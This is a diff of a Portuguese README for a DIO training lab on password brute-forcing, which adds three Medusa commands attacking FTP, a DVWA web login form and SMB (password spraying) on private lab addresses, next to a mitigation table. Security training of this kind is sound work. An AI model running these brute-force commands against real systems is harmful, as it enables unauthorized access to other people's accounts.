@@ -120,19 +120,26 @@ O **Medusa** é apresentado no treinamento para ilustrar tentativas automatizada
 | Web | Limitar a frequência de tentativas e monitorar falhas repetidas. |
 | SMB | Restringir o acesso à rede necessária e revisar permissões de compartilhamento. |
 
-Código: 
+
+Código: **Medusa**
+
+1- medusa -h 192.168.56.192 -u user.txt -p  pass.txt -m ftp -t 6
+
+2- medusa -h 192.168.56.192 -u user.txt -p  pass.txt -m http\
+-m PAGE:'/dwva/login.php' \
+-m FORM:'username=^USER^&password=^PASS^&Login=login' \
+-m 'FAIL=Login failed' -t 6
+
+3- medusa -h 192.168.56.102 -U smb_user.txt -P  senhas_spray.txt -M smbnt -t 2 -T 50
 
 
-## Referências
+## Recursos Úteis
 
 - [Material do desafio DIO](https://hermes.dio.me/files/assets/2dd3d3ad-b7e5-4325-8d1d-ddd8e7205fea.pdf)
 - [Manual do Nmap](https://nmap.org/book/)
 - [OWASP — Autenticação](https://cheatsheetseries.owasp.org/cheatsheets/Authentication_Cheat_Sheet.html)
 - [MITRE ATT&CK — Password Spraying](https://attack.mitre.org/techniques/T1110/003/)
 
-## Recursos Úteis
-
-Slide: Criando um Ataque Brute Force de senhas com Medusa e Kali Linux
 
 ## Documentações Oficiais
 
